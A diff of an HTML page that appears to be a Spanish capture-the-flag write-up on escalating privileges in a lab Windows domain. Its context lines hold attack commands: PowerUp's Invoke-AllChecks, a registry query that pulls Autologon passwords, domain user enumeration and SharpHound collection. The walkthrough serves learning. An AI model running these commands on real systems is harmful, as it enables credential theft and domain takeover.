@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -259,7 +258,7 @@ PS C:\Users\FSmith\Documents></span>
 <br><h3 class="post-title">Shell - svc_loanmgr</h3><br>
 
 <p class="plain-text">Para buscar posibles formas de escañar subimos e importamos el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1">PowerUp</a></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\FSmith\Documents> </span><span class="am">upload </span><span class="p">PowerUp.ps1
 </span><span class="az">
 Info: Uploading PowerUp.ps1 to C:\Users\FSmith\Documents\PowerUp.ps1  
@@ -273,7 +272,7 @@ PS C:\Users\FSmith\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al <code class="language-plaintext highlighter-rouge">invocar</code> el <code class="language-plaintext highlighter-rouge">modulo</code> y empezara a probar algunas posibles formas de <code class="language-plaintext highlighter-rouge">escalar</code>, entre la información encontramos <code class="language-plaintext highlighter-rouge">credenciales</code> en el apartado de <code class="language-plaintext highlighter-rouge">Autologon</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\FSmith\Documents> </span><span class="am">Invoke-AllChecks</span><span class="p">
 
 [*] Running Invoke-AllChecks
@@ -309,7 +308,7 @@ PS C:\Users\FSmith\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Esto tambien podemos verlo con el comando <code class="language-plaintext highlighter-rouge">reg</code> con la query hacia <code class="language-plaintext highlighter-rouge">winlogon</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\FSmith\Documents> </span><span class="am">reg </span><span class="p">query </span><span class="az">'HKLM\software\microsoft\windows nt\currentversion\winlogon' </span><span class="p">| </span><span class="am">Select-String </span><span class="p">DefaultDomainName,DefaultUserName,DefaultPassword  
 
     DefaultDomainName    REG_SZ    EGOTISTICALBANK
@@ -327,7 +326,7 @@ PS C:\Users\FSmith\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Esto es porque el usuario <code class="language-plaintext highlighter-rouge">svc_loanmanager</code> no existe a nivel local ni de <code class="language-plaintext highlighter-rouge">dominio</code>, el usuario que podria ser valido es <code class="language-plaintext highlighter-rouge">svc_loanmgr</code> que es bastante parecido al original</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\FSmith\Documents> </span><span class="am">net </span><span class="p">user /domain
 
 User accounts for \\
@@ -364,7 +363,7 @@ PS C:\Users\svc_loanmgr\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Para enumerar la <code class="language-plaintext highlighter-rouge">información</code> y privilegios en el <code class="language-plaintext highlighter-rouge">dominio</code> subiremos el modulo <a href="https://github.com/BloodHoundAD/BloodHound/blob/master/Collectors/SharpHound.ps1">SharpHound.ps1</a> con la función upload y lo importaremos en la <code class="language-plaintext highlighter-rouge">powershell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_loanmgr\Documents> </span><span class="am">upload </span><span class="p">SharpHound.ps1
 </span><span class="az">
 Info: Uploading SharpHound.ps1 to C:\Users\svc_loanmgr\Documents\SharpHound.ps1  
@@ -378,7 +377,7 @@ PS C:\Users\svc_loanmgr\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Invocamos el <code class="language-plaintext highlighter-rouge">modulo</code> indicando que recolecte toda la información del <code class="language-plaintext highlighter-rouge">dominio</code>, al hacerlo nos creara un <code class="language-plaintext highlighter-rouge">zip</code> con esta que podemos descargar usando <code class="language-plaintext highlighter-rouge">download</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_loanmgr\Documents> </span><span class="am">Invoke-BloodHound </span><span class="c1">-CollectionMethod </span><span class="p">All
 PS C:\Users\svc_loanmgr\Documents> </span><span class="am">dir</span><span class="p">
 
